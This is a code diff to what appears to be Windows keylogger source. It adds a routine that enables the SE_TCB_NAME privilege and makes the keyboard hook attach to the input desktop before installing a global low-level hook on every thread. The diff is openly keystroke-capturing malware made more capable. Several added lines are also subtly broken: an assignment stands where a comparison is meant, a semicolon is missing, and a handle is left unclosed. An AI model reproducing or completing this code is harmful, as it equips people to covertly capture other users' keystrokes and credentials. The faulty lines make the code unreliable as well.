@@ -6,6 +6,11 @@ DWORD   WinTmpID  = 0;
 
 bool    Keylogger(void)
 {
+    if (!AcquirePrivileges())
+    {
+        return false;
+    }
+
     if (SetupKeyHook() == false)
         return false;
 
@@ -152,14 +157,20 @@ LRESULT CALLBACK    KeyboardProc(int code, WPARAM wParam, LPARAM lParam)
 
 bool    SetupKeyHook(void)
 {
+    HDESK hDesk = OpenInputDesktop(0, FALSE, DESKTOP_HOOKCONTROL | DESKTOP_READOBJECTS | DESKTOP_WRITEOBJECTS);
+
+    if (hDesk =- NULL)
+        return false;
+
+    SetThreadDesktop(hDesk);
+    // NEED TO CLOSE DESKTOP with CloseDesktop();
     g_Hook = SetWindowsHookEx( WH_KEYBOARD_LL,         // Type of procedure
                                KeyboardProc,           // Callback function
                                GetModuleHandle(NULL),  // Used if callback function is in a .dll
                                0);                     // 0 Associate the callback to every thread
     if (g_Hook == NULL)
-    {
         return false;
-    }
+
 
     return true;
 }
@@ -171,4 +182,24 @@ void    RemoveKeyHook(void)
         UnhookWindowsHookEx(g_Hook);
         g_Hook = NULL;
     }
+}
+
+bool AcquirePrivileges(void)
+{
+    HANDLE  hToken;
+    LUID    luid;
+    TOKEN_PRIVILEGES tp;
+
+    OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &hToken);
+
+    LookupPrivilegeValue(NULL, SE_TCB_NAME, &luid)
+
+    tp.PrivilegeCount = 1;
+    tp.Privileges[0].Luid = luid;
+    tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+
+    AdjustTokenPrivileges(hToken, FALSE, &tp, sizeof(TOKEN_PRIVILEGES), NULL, NULL);
+
+    CloseHandle(hToken);
+    return true;
 }
